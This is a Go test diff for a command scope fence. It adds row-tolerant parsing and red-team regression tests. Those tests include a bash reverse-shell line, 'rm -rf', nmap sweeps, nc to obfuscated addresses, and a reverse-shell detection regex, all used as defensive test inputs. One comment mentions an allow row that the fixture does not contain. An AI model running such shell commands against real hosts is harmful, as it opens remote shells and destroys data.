@@ -9,6 +9,7 @@ package scoperules
 // and what the executor reads back when the fence refuses.
 
 import (
+	"encoding/json"
 	"strings"
 	"testing"
 )
@@ -32,16 +33,30 @@ func TestParseCommandSection(t *testing.T) {
 	if _, err := Parse([]byte(`{"enabled":true,"default_action":"record","rules":[]}`)); err != nil {
 		t.Fatalf("plain table rejected: %v", err)
 	}
+	// Document-level problems still refuse the set.
 	for name, doc := range map[string]string{
-		"bad action":     `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"review","rules":[{"id":"cf-1","action":"deny","target":"*","content":"*"}]}}`,
-		"bad regex":      `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"review","rules":[{"id":"cf-1","action":"block","target":"*","content":"(unclosed"}]}}`,
-		"bad target":     `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"review","rules":[{"id":"cf-1","action":"record","target":"bad host/path","content":"*"}]}}`,
-		"bad default":    `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"allow","rules":[]}}`,
-		"no target cell": `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"review","rules":[{"id":"cf-1","action":"record","content":"*"}]}}`,
+		"bad default": `{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"allow","rules":[]}}`,
 	} {
 		if _, err := Parse([]byte(doc)); err == nil {
 			t.Fatalf("%s: accepted an invalid command section", name)
 		}
+	}
+	// Row-level problems drop the ROW with a warning; the rest judges
+	// (红队 H33: one undecodable row used to cost the session its whole fence).
+	set, err := Parse([]byte(`{"enabled":true,"default_action":"record","rules":[],"command":{"enabled":true,"default_action":"review","rules":[
+		{"id":"cf-ok","action":"record","target":"*","content":"*"},
+		{"id":"cf-bad-action","action":"deny","target":"*","content":"*"},
+		{"id":"cf-bad-regex","action":"block","target":"*","content":"(unclosed"},
+		{"id":"cf-bad-target","action":"record","target":"bad host/path","content":"*"},
+		{"id":"cf-no-target","action":"record","content":"*"}]}}`))
+	if err != nil {
+		t.Fatalf("row-tolerant command parse: %v", err)
+	}
+	if len(set.Command.Rules) != 1 || set.Command.Rules[0].ID != "cf-ok" {
+		t.Fatalf("command rows after tolerance = %+v", set.Command.Rules)
+	}
+	if len(set.Command.Warnings) != 4 {
+		t.Fatalf("command warnings = %v", set.Command.Warnings)
 	}
 }
 
@@ -135,4 +150,100 @@ func TestJudgeCommandDisabled(t *testing.T) {
 	if _, judged := set.Judge("GET", "http://10.0.99.1/x"); !judged {
 		t.Fatal("disabling the command section disabled the traffic table")
 	}
+}
+
+// 红队回归（2026-11-29 探针）：each case is an attack or imprecision the
+// probe found, pinned at the judge seam.
+func TestRedTeamFixes(t *testing.T) {
+	rows := []map[string]any{
+		{"id": "cf-range", "action": "record", "target": "10.0.128.0/18", "content": "*"},
+		{"id": "cf-block", "action": "block", "target": "*", "content": `(?i)bash\s+-i\b[^|;&]*>&\s*/dev/(tcp|udp)/`},
+		{"id": "cf-rm", "action": "review", "target": "*", "content": `\brm\s+-[a-zA-Z]*[rRfF]`},
+	}
+	set, err := Parse([]byte(rtSetDoc(rows...)))
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Run("severity wins over row order", func(t *testing.T) {
+		// The allow row is FIRST; the content rows still decide.
+		v, _ := set.JudgeCommand("bash -i >& /dev/tcp/10.0.169.5/4444 0>&1")
+		if v.Action != "block" || v.RuleID != "cf-block" {
+			t.Fatalf("reverse shell = %v %v, want block/cf-block", v.Action, v.RuleID)
+		}
+		v, _ = set.JudgeCommand("rm -rf /tmp/x")
+		if v.Action != "review" || v.RuleID != "cf-rm" {
+			t.Fatalf("rm -rf = %v %v, want review/cf-rm", v.Action, v.RuleID)
+		}
+		v, _ = set.JudgeCommand("nmap -sV 10.0.169.138")
+		if v.Action != "record" {
+			t.Fatalf("in-range recon = %v, want record", v.Action)
+		}
+	})
+	t.Run("the refusal names only out-of-range targets", func(t *testing.T) {
+		v, _ := set.JudgeCommand("nmap 10.0.169.138 10.0.99.1")
+		if strings.Contains(v.Reason, "10.0.169.138") {
+			t.Fatalf("the in-range target was named as refused: %q", v.Reason)
+		}
+		if !strings.Contains(v.Reason, "target=10.0.99.1") {
+			t.Fatalf("the out-of-range target is missing: %q", v.Reason)
+		}
+	})
+	t.Run("a wider sweep than the row is not covered by it", func(t *testing.T) {
+		v, _ := set.JudgeCommand("nmap -p80 10.0.128.0/17")
+		if v.Action == "record" {
+			t.Fatalf("a /17 sweep passed a /18 row: %+v", v)
+		}
+	})
+	t.Run("extraction", func(t *testing.T) {
+		cases := []struct {
+			name, cmd, mustSee string
+		}{
+			{"tld generalization .internal", "nmap target.internal", "target.internal"},
+			{"tld case-blind", "nmap EVIL.COM", "evil.com"},
+			{"single-label after @", "ssh admin@intranet", "intranet"},
+			{"bare ipv6", "nc -6 2001:db8::1 4444", "2001:db8::1"},
+			{"hex integer", "nc 0x0a006301 80", "10.0.99.1"},
+			{"leading-zero dotted (octal per inet_aton)", "nc 010.000.000.001 80", "8.0.0.1"},
+			{"mixed hex dotted", "nc 0x0a.0.99.1 80", "10.0.99.1"},
+			{"assignment is a target", "T=10.0.99.1; nmap $T", "10.0.99.1"},
+			{"/dev/tcp is not a cidr", "bash -i >& /dev/tcp/10.0.99.9/4444 0>&1", "10.0.99.9"},
+		}
+		for _, c := range cases {
+			got := CommandTargets(c.cmd)
+			found := false
+			for _, g := range got {
+				if g == c.mustSee {
+					found = true
+				}
+			}
+			if !found {
+				t.Errorf("%s: targets = %v, want %q", c.name, got, c.mustSee)
+			}
+		}
+		// Innocent literals stay non-targets.
+		for _, c := range []struct{ name, cmd, mustNotSee string }{
+			{"double equals stays a version", "pip install pkg==1.2.3.4", "1.2.3.4"},
+		} {
+			for _, g := range CommandTargets(c.cmd) {
+				if g == c.mustNotSee {
+					t.Errorf("%s: %q extracted as a target", c.name, c.mustNotSee)
+				}
+			}
+		}
+	})
+}
+
+// rtSetDoc builds one manifest document whose command section carries rows
+// in table order (mirrors the probe fixture that found the ordering defect).
+func rtSetDoc(rows ...map[string]any) string {
+	list := make([]any, 0, len(rows))
+	for _, r := range rows {
+		list = append(list, r)
+	}
+	doc := map[string]any{
+		"enabled": true, "default_action": "record", "shadow": false, "rules": []any{},
+		"command": map[string]any{"enabled": true, "default_action": "review", "rules": list},
+	}
+	b, _ := json.Marshal(doc)
+	return string(b)
 }
